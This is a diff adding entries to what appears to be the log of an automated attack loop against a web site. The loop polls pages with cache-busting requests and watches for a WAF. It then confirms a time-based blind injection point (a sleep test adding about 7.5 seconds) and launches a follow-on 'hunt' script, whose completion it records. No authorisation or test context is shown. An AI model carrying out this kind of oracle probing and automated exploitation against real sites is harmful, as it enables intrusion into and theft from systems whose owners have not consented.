@@ -35313,3 +35313,15 @@ iter44 Tue Dec 29 01:38:18 UTC 2026 /?cb -> 000 140731B [] waf=0 | /index.php?cb
 marker=0B last=marker 2026-12-29T01:26:08+00:00
 iter45 Tue Dec 29 01:41:12 UTC 2026 /?cb -> 000 140731B [] waf=0 | /index.php?cb -> 000 0B [] waf=0
 marker=0B last=marker 2026-12-29T01:26:08+00:00
+iter46 Tue Dec 29 01:44:09 UTC 2026 /?cb -> 000 140731B [] waf=0 | /index.php?cb -> 000 0B [] waf=0
+marker=0B last=marker 2026-12-29T01:26:08+00:00
+iter47 Tue Dec 29 01:47:03 UTC 2026 /?cb -> 000 140731B [] waf=0 | /index.php?cb -> 000 0B [] waf=0
+marker=6431201B last=marker 2026-12-29T01:47:00+00:00
+iter48 Tue Dec 29 01:49:54 UTC 2026 /?cb -> 200 140731B [x-litespeed-cache-control: public,max-age=604800,x-litespeed-cache: miss,] waf=0 | /index.php?cb -> 301 0B [x-litespeed-cache-control: no-cache,] waf=0
+marker=6431706B last=marker 2026-12-29T01:49:38+00:00
+*** GATE CANDIDATE iter48 mode=curl (cache-busted dynamic 200, no WAF) ***
+oracle true -> 200 6.101086 80 I3405BEGIN=1 | sleep7 -> 200 13.618804 80 I3405BEGIN=1 | delta=7.52
+*** GENUINE RECOVERY iter48: RAW c3405 sleep-oracle confirmed; launching hunt8154.sh ***
+hunt-trigger -> 200 7.194765 119
+hunt poll try1 -> hunt8154.txt 200 17283 | hunt8154.done 404 116963
+HUNT COMPLETE try1
